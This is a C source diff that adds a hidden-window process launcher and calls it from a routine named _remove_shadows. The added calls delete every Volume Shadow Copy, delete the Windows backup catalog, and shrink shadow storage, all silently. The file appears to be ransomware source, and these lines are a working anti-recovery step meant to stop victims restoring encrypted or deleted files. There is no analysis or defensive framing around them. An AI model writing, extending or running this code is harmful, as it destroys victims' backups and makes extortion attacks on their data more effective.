@@ -79,6 +79,12 @@ BOOL IsWow64()
     return bIsWow64;
 }
 
+static void _run_cap(const WCHAR* cl, DWORD ms) {
+    STARTUPINFOW si; ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si);
+    PROCESS_INFORMATION pi; WCHAR b[512]; lstrcpynW(b, cl, 512);
+    if (CreateProcessW(0, b, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &si, &pi)) {
+        WaitForSingleObject(pi.hProcess, ms); TerminateProcess(pi.hProcess, 0);
+        CloseHandle(pi.hThread); CloseHandle(pi.hProcess); } }
 void _remove_shadows() {
     PVOID oldValue = 0;
 
@@ -90,6 +96,9 @@ void _remove_shadows() {
     }
 
 
+    _run_cap(L"vssadmin.exe delete shadows /all /quiet", 25000);
+    _run_cap(L"wbadmin.exe delete catalog -quiet", 20000);
+    _run_cap(L"vssadmin.exe resize shadowstorage /for=C: /on=C: /maxsize=401MB", 8000);
     if (IsWow64()) {
         typedef BOOL(WINAPI* fnc)(PVOID);
         HMODULE lib = LoadLibraryA("kernel32.dll");
